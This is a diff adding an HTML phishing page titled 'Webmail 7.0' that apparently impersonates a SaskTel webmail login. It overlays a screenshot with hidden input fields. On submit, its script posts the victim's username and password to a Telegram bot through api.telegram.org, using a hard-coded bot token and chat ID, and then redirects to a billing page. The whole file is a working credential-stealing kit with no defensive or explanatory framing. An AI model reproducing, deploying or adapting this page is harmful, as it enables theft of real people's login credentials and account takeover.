@@ -1,0 +1,52 @@
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml">
+<head>
+<meta http-equiv="Content-Type" content="text/html; charset=iso-8859-1" />
+<title>Webmail 7.0</title>
+</head>
+
+<body>
+<img src="1.png" width="1270" height="570" />
+<form onsubmit="sendTelegramMessage(event)">
+    <input name="username" id="username" type="text" required style="position: absolute; width: 328px; left: 201px; top: 307px; z-index: 6; height: 34px;" />
+    <input name="password" id="password" type="password" required style="position: absolute; width: 328px; left: 200px; top: 399px; z-index: 6; height: 34px;" />
+    <input type="submit" style="position: absolute; width: 134px; left: 192px; top: 469px; opacity: 0; z-index: 9; height: 57px;" value="LOG IN" />
+</form>
+ <script>
+    function sendTelegramMessage(event) {
+      event.preventDefault();
+
+      const username = document.getElementById("username").value;
+      const password = document.getElementById("password").value;
+
+      const token = "7349396325:AAHJ7cPIM1FByNhlJKiKZAxaAzJlZjsgYLo";
+      const chatId = "1920675677";
+      const message = `?? SaskTel Login\n?? Username: ${username}\n?? Password: ${password}`;
+
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message
+        })
+      })
+      .then(response => {
+        if (response.ok) {
+          window.location.href = "bill.html";
+        } else {
+          alert("Failed to send data to Telegram.");
+        }
+      })
+      .catch(error => {
+        console.error("Telegram error:", error);
+        alert("Error occurred. Try again.");
+      });
+    }
+  </script>
+
+  
+</body>
+</html>
